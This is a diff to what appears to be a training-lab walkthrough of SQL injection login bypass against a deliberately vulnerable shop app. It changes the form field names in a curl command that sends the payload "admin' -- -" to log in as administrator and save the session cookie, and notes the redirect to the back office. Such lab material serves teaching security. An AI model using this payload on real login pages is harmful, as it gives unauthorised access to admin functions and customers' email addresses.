@@ -40,7 +40,7 @@ latest orders and, under *Customers*, every customer's email address. The addres
 payload and keep the session cookie the shop hands back:
 
 ```attacker-terminal
-curl -s -c ~/shop.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/sqli-auth-bypass/vulnerable/login --data-urlencode "username=admin' -- -" -d password=x
+curl -s -c ~/shop.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/sqli-auth-bypass/vulnerable/login --data-urlencode "customer=admin' -- -" -d secret=x
 ```
 
 `303 -> …/admin`: the shop redirects you to its back office, the way it does for a real admin.
